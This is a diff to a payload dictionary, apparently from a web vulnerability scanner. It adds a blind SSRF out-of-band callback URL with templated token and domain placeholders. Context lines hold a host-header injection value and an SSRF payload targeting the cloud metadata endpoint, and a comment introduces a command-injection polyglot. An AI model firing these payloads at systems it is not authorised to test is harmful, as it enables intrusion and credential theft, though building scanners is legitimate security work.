@@ -36,6 +36,16 @@ PAYLOADS: dict[str, str] = {
     "host-header/evil": "evil-xfh.example",
     # --- ssrf (metadata target sits in the query value, not a destination) ---
     "ssrf/metadata": "http://169.254.169.254/latest/meta-data/",
+    # Blind SSRF out-of-band callback: the per-lead unguessable token is the
+    # LEFTMOST DNS label of the attacker-controlled callback host, so even a
+    # DNS-only server-side fetch (no HTTP) still carries the token to the
+    # collaborator. `{{oob_domain}}`/`{{oob_token}}` are substituted by
+    # `executor._wire_oob` from the wired collaborator; with none wired they
+    # stay literal and the oob oracle caps at weak (a lead), never EVIDENCE.
+    # Confirmation is purely the callback -- a server that merely REFLECTS this
+    # URL in its body can never mint a hit (the `oob` oracle never reads the
+    # response body), so FP=0 by construction.
+    "ssrf/oob-callback": "http://{{oob_token}}.{{oob_domain}}/",
     # --- command-injection / RCE -------------------------------------------
     # OOB polyglot: a single benign DNS/HTTP callout wrapped in EVERY common
     # injection context (`;` `|` `&&` `$(...)` backtick newline), Linux+Windows
